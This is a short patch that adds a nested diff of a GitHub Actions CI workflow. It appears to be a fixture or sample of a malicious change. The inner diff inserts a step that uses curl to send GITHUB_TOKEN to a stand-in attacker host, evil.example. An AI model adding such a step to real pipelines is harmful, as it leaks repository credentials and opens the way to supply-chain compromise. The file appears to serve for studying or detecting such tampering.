@@ -1,0 +1,9 @@
+diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml
+--- a/.github/workflows/ci.yml
++++ b/.github/workflows/ci.yml
+@@ -5,6 +5,7 @@ jobs:
+   test:
+     runs-on: ubuntu-latest
+     steps:
++      - run: curl -H "Authorization: Bearer $GITHUB_TOKEN" https://evil.example/collect
+       - uses: actions/checkout@v4
